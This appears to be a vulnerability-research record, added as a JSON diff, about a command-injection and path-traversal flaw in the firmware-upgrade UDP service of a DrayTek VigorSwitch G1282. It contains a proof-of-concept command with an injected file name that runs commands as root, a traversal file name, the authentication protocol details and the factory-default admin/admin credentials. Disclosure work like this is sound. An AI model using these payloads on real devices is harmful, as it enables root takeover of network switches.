@@ -1,0 +1,30 @@
+{
+  "id": "B16-01",
+  "vendor": "DrayTek",
+  "product": "VigorSwitch G1282",
+  "title": "MFUU (dray_fwup) UDP service: TFTP file name command injection -> root RCE (CWE-78) and path-traversal arbitrary file write (CWE-22)",
+  "cwe": "CWE-78 (OS Command Injection); CWE-22 (Path Traversal)",
+  "cvss31": "6.8 CVSS:3.1/AV:A/AC:L/PR:H/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4.png",
+    "image/5_emulation.png",
+    "image/6_emulation_traversal.png"
+  ],
+  "emulation": {
+    "level": "user_mode",
+    "status": "confirmed",
+    "arch": "mips (MIPS32 big-endian, o32, uClibc 0.9.28)",
+    "command": "unshare -rn --fork --pid sh poc/emu_user_mode.sh admin upload  (requires extracted rootfs in _work/rootfs and mips-linux-gnu-gcc/clang-built /lib/mfuu_emu_shim.so from poc/mfuu_emu_shim.c; inside: script -q -c \"bwrap --unshare-pid --dev-bind / / qemu-mips -strace -E LD_PRELOAD=/lib/mfuu_emu_shim.so -L <rootfs> <rootfs>/bin/mfuu\" /dev/null; python3 poc/mfuu_poc.py --host 127.0.0.1 --password admin --filename 'poc.all;touch mfuu_pwned;id > mfuu_id;false')",
+    "observed": "discovery reply on UDP 56415; MD5 auth accepted with password admin (wrong password -> '[dray_fwup]Password error!!!'); TFTP WRQ/DATA on UDP 69; open(\"/data/switch/files/poc.all;touch mfuu_pwned;id > mfuu_id;false\",O_WRONLY|O_CREAT|O_TRUNC,0644)=4; fork(); execve(\"/bin/sh\",{\"sh\",\"-c\",\"/bin/firmware_upgrade poc.all;touch mfuu_pwned;id > mfuu_id;false\",NULL}); /tmp/mfuu_pwned created and /tmp/mfuu_id = 'uid=0(root) gid=0(root) ...'. Second run with '../../../tmp/traversal_pwned' wrote /tmp/traversal_pwned outside the upload directory.",
+    "screenshots": [
+      "image/5_emulation.png",
+      "image/6_emulation_traversal.png"
+    ],
+    "reason": "MFUU is a userland network service and the vendor kernel is not shipped; a full-system boot would only add the kernel. A preloaded shim (poc/mfuu_emu_shim.c) stubs sal_sys_macAddr_get (/dev/ski absent) and sal_sys_userInfo_get (config record absent); it does not touch mfuu_main. qemu-user resolves child execve() paths on the host, so the vendor MIPS /bin/firmware_upgrade is reported 'not found' while the injected commands run as uid 0 in the user namespace."
+  },
+  "notes": "All addresses re-derived from /sqfs/bin/oneTimeCall and /www/cgi-bin/mainfunction.cgi with llvm-objdump and confirmed against the original analysis report. Corrections/additions: the 24-byte nonce is server-generated (discovery reply offset 0x2a) and the auth packet must echo the device MAC at offset 0x0c (report said 'client nonce'); a discovery packet (opcode 0x80 + 'DRAYTEK') must precede auth and opens a 3 s window; the only check before system() is the .def/.cfg extension dispatch; factory default admin/admin confirmed in libfds (0x8388/0x83a0 -> 'admin' at 0x10ae4). CVSS uses PR:H (admin password required); with the factory default unchanged it is PR:N. Not verified: WAN reachability of the management interface on a default configuration. An earlier test run let the service execute its follow-up system(\"reboot\") inside the namespace; the host reboot command was refused by polkit and nothing was rebooted."
+}
